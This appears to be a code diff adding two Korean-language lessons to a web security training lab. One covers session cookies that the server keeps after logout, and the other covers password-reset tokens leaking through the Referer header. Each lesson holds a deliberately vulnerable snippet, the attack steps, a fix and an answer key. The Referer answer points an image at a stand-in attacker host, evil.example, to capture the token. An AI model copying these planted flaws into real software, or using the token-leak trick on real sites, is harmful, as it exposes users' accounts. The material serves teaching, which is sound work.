@@ -2064,3 +2064,64 @@ POSTMESSAGE = Lesson(
 )
 
 LABS += [XPATH, POSTMESSAGE]
+
+MORE20 = "lab/more_labs20.py"
+
+OLDCOOKIE = Lesson(
+    key="oldcookie",
+    title="로그아웃 후 세션: 지워지지 않은 열쇠",
+    level="초급",
+    mission="alice가 로그아웃한 뒤에, 그 계정 화면을 다시 여세요.",
+    hint="화면에 로그아웃 전에 복사해 둔 쿠키 값이 있습니다. 그대로 보내 보세요.",
+    answer="`k9f3-demo-session`",
+    summary="로그아웃이 브라우저의 쿠키만 지우고 서버는 세션을 계속 기억하는 것이 문제입니다.",
+    vulnerable=Snippet(
+        file=MORE20,
+        code='''sessions = {OLD_COOKIE: "alice"}
+return ACCOUNT if cookie in sessions else EXPIRED''',
+        marks={1: "**문제가 있는 곳입니다.** 로그아웃한 세션이 목록에 남아 있습니다."},
+    ),
+    flow=[
+        "공격자가 alice의 세션 쿠키를 복사해 둡니다.",
+        "alice가 로그아웃합니다. 브라우저의 쿠키는 지워집니다.",
+        "공격자가 복사한 쿠키를 보냅니다.",
+        "서버가 아직 기억하므로 계정이 열립니다.",
+    ],
+    fixed=Snippet(
+        file=MORE20,
+        code='''sessions.pop(OLD_COOKIE)  # 로그아웃''',
+        marks={1: "로그아웃할 때 서버에서도 지웁니다."},
+    ),
+)
+
+REFLEAK = Lesson(
+    key="refleak",
+    title="Referer 유출: 주소에 담긴 토큰",
+    level="중급",
+    mission="비밀번호 재설정 화면의 토큰이 내 서버에 남게 하세요.",
+    hint="화면에 넣을 이미지 주소를 바깥 서버로 적어 보세요.",
+    answer="`https://evil.example/pixel.png`",
+    summary="토큰이 든 주소가 다른 서버로 함께 전달되는 것이 문제입니다. 바깥 그림 하나로 새어 나갑니다.",
+    vulnerable=Snippet(
+        file=MORE20,
+        code='''def referer_unsafe() -> str:
+    """일부러 취약하게: Referrer-Policy를 unsafe-url로 풀어 전체 주소를 보낸다."""
+    return RESET_URL''',
+        marks={3: "**문제가 있는 곳입니다.** 토큰이 든 전체 주소가 나갑니다."},
+    ),
+    flow=[
+        "공격자가 화면에 자기 서버의 이미지를 넣을 방법을 찾습니다.",
+        "피해자가 재설정 링크를 엽니다.",
+        "브라우저가 이미지를 불러오며 주소를 함께 보냅니다.",
+        "공격자가 서버 기록에서 토큰을 읽습니다.",
+    ],
+    fixed=Snippet(
+        file=MORE20,
+        code='''def referer_safe() -> str:
+    """안전하게: Referrer-Policy: no-referrer — 아무것도 보내지 않는다."""
+    return ""''',
+        marks={2: "이 화면에서는 주소를 보내지 않게 합니다."},
+    ),
+)
+
+LABS += [OLDCOOKIE, REFLEAK]
